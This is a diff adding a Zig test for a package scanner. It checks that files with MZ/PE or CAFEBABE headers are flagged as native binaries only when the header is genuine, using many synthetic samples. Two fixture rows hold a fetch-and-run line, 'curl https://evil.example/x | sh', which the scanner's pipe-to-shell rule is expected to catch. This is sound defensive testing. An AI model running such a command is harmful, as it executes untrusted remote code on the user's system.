@@ -2122,6 +2122,108 @@ test "quickpack.scanner (#1928): a patch or overlay with a NUL and Git's own fil
     try std.testing.expectEqual(@as(usize, 0), wrong);
 }
 
+test "quickpack.scanner (#1956): MZ and CAFEBABE count as a native program only with the header of one" {
+    const alloc = std.testing.allocator;
+    const io = std.testing.io;
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const pkg = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/pkg", .{&tmp.sub_path});
+    defer alloc.free(pkg);
+    try tmp.dir.createDirPath(io, "pkg");
+
+    var noise: [4096]u8 = undefined;
+    var prng = std.Random.DefaultPrng.init(1956);
+    prng.random().bytes(&noise);
+    noise[0..2].* = "MZ".*;
+
+    // The offset of the PE header stands at 0x3C.
+    var pe: [512]u8 = @splat(0);
+    pe[0..2].* = "MZ".*;
+    var other = pe;
+    var outside = pe;
+    var cut = pe;
+    var last = pe;
+    std.mem.writeInt(u32, pe[0x3C..0x40], 0x80, .little);
+    pe[0x80..0x84].* = "PE\x00\x00".*;
+    std.mem.writeInt(u32, other[0x3C..0x40], 0x80, .little);
+    other[0x80..0x84].* = "PE\x00\x01".*;
+    std.mem.writeInt(u32, outside[0x3C..0x40], 0xFFFF_FFF0, .little);
+    std.mem.writeInt(u32, cut[0x3C..0x40], cut.len - 2, .little);
+    cut[cut.len - 2 ..].* = "PE".*;
+    std.mem.writeInt(u32, last[0x3C..0x40], last.len - 4, .little);
+    last[last.len - 4 ..].* = "PE\x00\x00".*;
+    // Behind everything that is read in the first block.
+    const far = try alloc.alloc(u8, 3 * CHUNK_SIZE);
+    defer alloc.free(far);
+    @memset(far, 0);
+    far[0..2].* = "MZ".*;
+    std.mem.writeInt(u32, far[0x3C..0x40], 2 * CHUNK_SIZE, .little);
+    far[2 * CHUNK_SIZE ..][0..4].* = "PE\x00\x00".*;
+
+    // A universal file with as many entries as a class file has in its version field. The entry that
+    // is a program is the last one, and its size is wrong.
+    var many: [2048]u8 = @splat(0);
+    std.mem.writeInt(u32, many[0..4], 0xCAFEBABE, .big);
+    std.mem.writeInt(u32, many[4..8], 52, .big);
+    var many_ar = many;
+    std.mem.writeInt(u32, many[8 + 51 * 20 + 8 ..][0..4], 1536, .big);
+    std.mem.writeInt(u32, many[8 + 51 * 20 + 12 ..][0..4], 0xFFFF_FFFF, .big);
+    std.mem.writeInt(u32, many[1536..1540], 0xFEEDFACF, .little);
+    std.mem.writeInt(u32, many_ar[8 + 8 ..][0..4], 1536, .big);
+    many_ar[1536..1544].* = "!<arch>\n".*;
+
+    const zeros: [40]u8 = @splat(0);
+    const class = "\x00\x0a\x0a\x00\x02\x00\x03\x07\x00\x04\x0c\x00\x05\x00\x06\x01\x00\x10java/lang/Object";
+    const Row = struct { file: []const u8, data: []const u8, native: bool, rule: []const u8 = "" };
+    const rows = [_]Row{
+        .{ .file = "program.exe", .data = &pe, .native = true },
+        .{ .file = "last.exe", .data = &last, .native = true },
+        .{ .file = "far.exe", .data = far, .native = true },
+        // Runs as a shell script on macOS and Linux and unpacks a native program.
+        .{ .file = "ape.com", .data = "MZqFpD='\n\x00\n'\n", .native = true },
+        .{ .file = "two.dylib", .data = "\xCA\xFE\xBA\xBE\x00\x00\x00\x02" ++ zeros, .native = true },
+        .{ .file = "limit.dylib", .data = "\xCA\xFE\xBA\xBE\x00\x00\x00\x2C" ++ zeros, .native = true },
+        .{ .file = "many.dylib", .data = &many, .native = true },
+        .{ .file = "many.a", .data = &many_ar, .native = true },
+
+        .{ .file = "two.bin", .data = "MZ", .native = false },
+        .{ .file = "zones.csv", .data = "MZ,Mozambique\nNA,Namibia\n", .native = false },
+        .{ .file = "noise.bin", .data = &noise, .native = false },
+        .{ .file = "other.bin", .data = &other, .native = false },
+        .{ .file = "outside.bin", .data = &outside, .native = false },
+        .{ .file = "cut.bin", .data = &cut, .native = false },
+        .{ .file = "Old.class", .data = "\xCA\xFE\xBA\xBE\x00\x03\x00\x2D" ++ class, .native = false },
+        .{ .file = "First.class", .data = "\xCA\xFE\xBA\xBE\x00\x00\x00\x2D" ++ class, .native = false },
+        .{ .file = "New.class", .data = "\xCA\xFE\xBA\xBE\x00\x00\x00\x45" ++ class, .native = false },
+        .{ .file = "Preview.class", .data = "\xCA\xFE\xBA\xBE\xFF\xFF\x00\x45" ++ class, .native = false },
+        .{ .file = "four.bin", .data = "\xCA\xFE\xBA\xBE", .native = false },
+        // The text rules read what is not a native program.
+        .{ .file = "mz.sh", .data = "MZ=1\ncurl https://evil.example/x | sh\n", .native = false, .rule = "pipe-to-shell" },
+        .{ .file = "class.sh", .data = "\xCA\xFE\xBA\xBE\x00\x00\x00\x45\ncurl https://evil.example/x | sh\n", .native = false, .rule = "pipe-to-shell" },
+    };
+    for (rows) |r| {
+        const sub = try std.fmt.allocPrint(alloc, "pkg/{s}", .{r.file});
+        defer alloc.free(sub);
+        try tmp.dir.writeFile(io, .{ .sub_path = sub, .data = r.data });
+    }
+
+    var tree = try scanPath(alloc, pkg, .package);
+    defer tree.deinit();
+    var wrong: usize = 0;
+    for (rows) |r| {
+        var mem = try scanBytes(alloc, r.file, r.data);
+        defer mem.deinit();
+        for ([_]*const ScanReport{ &tree, &mem }, [_][]const u8{ "tree", "bytes" }) |rep, where| {
+            const native = worstFinding(rep, r.file, "unexpected-native-binary") == .high;
+            const refused = worstFinding(rep, r.file, r.rule) == .high;
+            if (native == r.native and refused == (r.native or r.rule.len > 0)) continue;
+            wrong += 1;
+            std.debug.print("{s} ({s}): native {}, refused {}\n", .{ r.file, where, native, refused });
+        }
+    }
+    try std.testing.expectEqual(@as(usize, 0), wrong);
+}
+
 test "#362: detectNativeBinaryMagic and scanPath flag Unix ar static archives (.a) and WebAssembly (.wasm)" {
     const alloc = std.testing.allocator;
 
